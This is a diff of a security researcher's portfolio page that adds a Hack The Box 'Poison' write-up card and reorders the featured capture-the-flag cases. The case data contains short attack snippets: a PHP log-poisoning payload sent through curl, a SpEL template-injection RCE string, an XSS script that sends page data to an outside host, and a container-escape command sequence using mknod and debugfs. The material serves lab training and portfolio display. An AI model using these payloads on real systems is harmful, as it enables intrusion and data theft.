@@ -49,11 +49,11 @@
         <h1>Maks Huseynli.<br>Security researcher,<br><em>curious by default.</em></h1>
         <p class="hero-lede">I take systems apart to see how they really work — web apps, Active Directory, industrial protocols, radios — and write down the root cause behind every break.</p>
         <div class="hero-actions">
-          <a class="btn btn-primary" href="writeups/redpanda.html">Read the latest write-up →</a>
+          <a class="btn btn-primary" href="writeups/poison.html">Read the latest write-up →</a>
           <a class="btn btn-ghost" href="methodology.html">How I work</a>
         </div>
         <div class="hero-stats">
-          <div><b>16</b><span>Write-ups</span></div>
+          <div><b>17</b><span>Write-ups</span></div>
           <div><b>10+</b><span>Tools</span></div>
           <div><b>Web · AD · OT · RF</b><span>Research areas</span></div>
           <div><b>CPTS</b><span>Exam · Dec 2026</span></div>
@@ -61,11 +61,12 @@
       </div>
 
       <div class="case" aria-label="Featured write-ups">
-        <div class="case-head"><span id="caseLabel">Case 01: SSTI → XXE</span><span>Featured</span></div>
+        <div class="case-head"><span id="caseLabel">Case 01: LFI → RCE</span><span>Featured</span></div>
         <div class="case-tabs" role="tablist">
-          <button class="case-tab" role="tab" aria-selected="true" data-case="0">RedPanda (HTB)</button>
-          <button class="case-tab" role="tab" aria-selected="false" data-case="1">Robots (THM)</button>
-          <button class="case-tab" role="tab" aria-selected="false" data-case="2">Umbrella (THM)</button>
+          <button class="case-tab" role="tab" aria-selected="true" data-case="0">Poison (HTB)</button>
+          <button class="case-tab" role="tab" aria-selected="false" data-case="1">RedPanda (HTB)</button>
+          <button class="case-tab" role="tab" aria-selected="false" data-case="2">Robots (THM)</button>
+          <button class="case-tab" role="tab" aria-selected="false" data-case="3">Umbrella (THM)</button>
         </div>
         <div class="case-body" role="tabpanel">
           <h3 id="caseTitle"></h3>
@@ -98,6 +99,7 @@
             <button class="chip" aria-pressed="true" data-filter="all">All</button>
             <button class="chip" aria-pressed="false" data-filter="web">Web</button>
             <button class="chip" aria-pressed="false" data-filter="linux">Linux</button>
+            <button class="chip" aria-pressed="false" data-filter="freebsd">FreeBSD</button>
             <button class="chip" aria-pressed="false" data-filter="ot">ICS / OT</button>
             <button class="chip" aria-pressed="false" data-filter="ad">Active Directory</button>
             <button class="chip" aria-pressed="false" data-filter="docker">Docker</button>
@@ -109,6 +111,13 @@
         </div>
 
         <div class="grid" id="grid">
+
+          <a class="post t-web reveal" href="writeups/poison.html" data-tags="web freebsd" data-search="poison hack the box htb web freebsd medium php lfi local file inclusion include log poisoning apache access log user-agent rce reverse shell pwdbackup base64 password reuse zip john vnc xvnc des ssh tunnel port forwarding privilege escalation">
+            <div class="post-meta"><b>Hack The Box</b><span>Medium</span></div>
+            <h3>Poison</h3>
+            <p>A PHP "script tester" passes our input straight to <code>include()</code>. Our User-Agent lands in Apache's access log, and including that log turns it into RCE. A password behind 13 layers of base64, password reuse on a zip holding a DES-wrapped VNC password, and a root desktop on localhost reached through an SSH tunnel.</p>
+            <div class="post-foot"><div class="tags"><span class="tag">Web</span><span class="tag">FreeBSD</span><span class="tag medium">Medium</span></div><span class="post-go">Read →</span></div>
+          </a>
 
           <a class="post t-web reveal" href="writeups/redpanda.html" data-tags="web linux" data-search="redpanda red panda hack the box htb web linux easy java spring boot thymeleaf ssti spel blacklist bypass rce runtime exec pspy cron log injection user-agent path traversal exif artist exiftool xxe jdom saxbuilder ssh key privilege escalation">
             <div class="post-meta"><b>Hack The Box</b><span>Easy</span></div>
@@ -328,21 +337,28 @@
     const esc = s => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
     const cases = [
       {
-        label: 'Case 01: SSTI → XXE', title: 'RedPanda — Hack The Box', link: 'writeups/redpanda.html',
+        label: 'Case 01: LFI → RCE', title: 'Poison — Hack The Box', link: 'writeups/poison.html',
+        summary: 'A "script tester" passes our file name straight to include(). Apache writes our User-Agent into its log — and include() runs the log as PHP.',
+        code: [['c', '// 1. plant PHP in the access log'], ['k', 'curl -A "<?php system($_GET[\'cmd\']); ?>" http://poison/'], ['', 'GET /browse.php?file=/var/log/httpd-access.log&cmd=id'], ['c', '// uid=80(www) — the log line became code']],
+        facts: [['Foothold', 'LFI + log poisoning → RCE'], ['Pivot', 'base64 ×13 password → SSH'], ['Root', 'root VNC via SSH tunnel']],
+        tags: ['Web', 'FreeBSD', 'Medium']
+      },
+      {
+        label: 'Case 02: SSTI → XXE', title: 'RedPanda — Hack The Box', link: 'writeups/redpanda.html',
         summary: 'A Thymeleaf search box blocks $, _ and ~ — but not *{}. One SpEL expression later, a root cron job reads attacker-controlled logs.',
         code: [['c', '// blacklist: $ _ ~   →   selection expression slips through'], ['', 'POST /search'], ['k', 'name=*{T(java.lang.Runtime).getRuntime().exec("id")}'], ['c', '// uid=1000(woodenk) — foothold']],
         facts: [['Foothold', 'SpEL SSTI → RCE'], ['Pivot', 'UA log injection + EXIF path traversal'], ['Root', 'XXE leaks root SSH key']],
         tags: ['Web', 'Java', 'Easy']
       },
       {
-        label: 'Case 02: XSS → SSRF', title: 'Robots — TryHackMe', link: 'writeups/robots.html',
+        label: 'Case 03: XSS → SSRF', title: 'Robots — TryHackMe', link: 'writeups/robots.html',
         summary: 'The md5(username+ddmm) form is a rabbit hole. An admin who reviews new users is the real way in.',
         code: [['c', '// stored XSS in username, same-origin read of phpinfo'], ['k', '<script>fetch("/server_info.php")'], ['k', '  .then(r=>r.text()).then(t=>fetch("//10.0.0.1/?"+btoa(t)))<\/script>'], ['c', '// HttpOnly PHPSESSID leaks from the phpinfo body']],
         facts: [['Foothold', 'Stored XSS → session'], ['Pivot', 'SSRF + chisel to MariaDB'], ['Root', 'sudo curl -K, sudo apache2']],
         tags: ['Web', 'XSS', 'Hard']
       },
       {
-        label: 'Case 03: Container escape', title: 'Umbrella — TryHackMe', link: 'writeups/umbrella.html',
+        label: 'Case 04: Container escape', title: 'Umbrella — TryHackMe', link: 'writeups/umbrella.html',
         summary: 'An anonymous Docker Registry ships the app image. The secret is not in the code — it is in the image config.',
         code: [['', 'GET /v2/umbrella/timetracking/manifests/latest'], ['c', '// config blob → "Env": ["DB_PASS=…"]'], ['k', 'mknod hostdisk b 253 0   # inside container'], ['k', 'debugfs -R "cat /root/root.txt" /proc/$PID/root/hostdisk'], ['c', '// CAP_MKNOD: read the host disk raw']],
         facts: [['Foothold', 'Registry ENV leak → eval() RCE'], ['Pivot', 'MD5 crack + credential reuse'], ['Root', 'CAP_MKNOD + debugfs']],
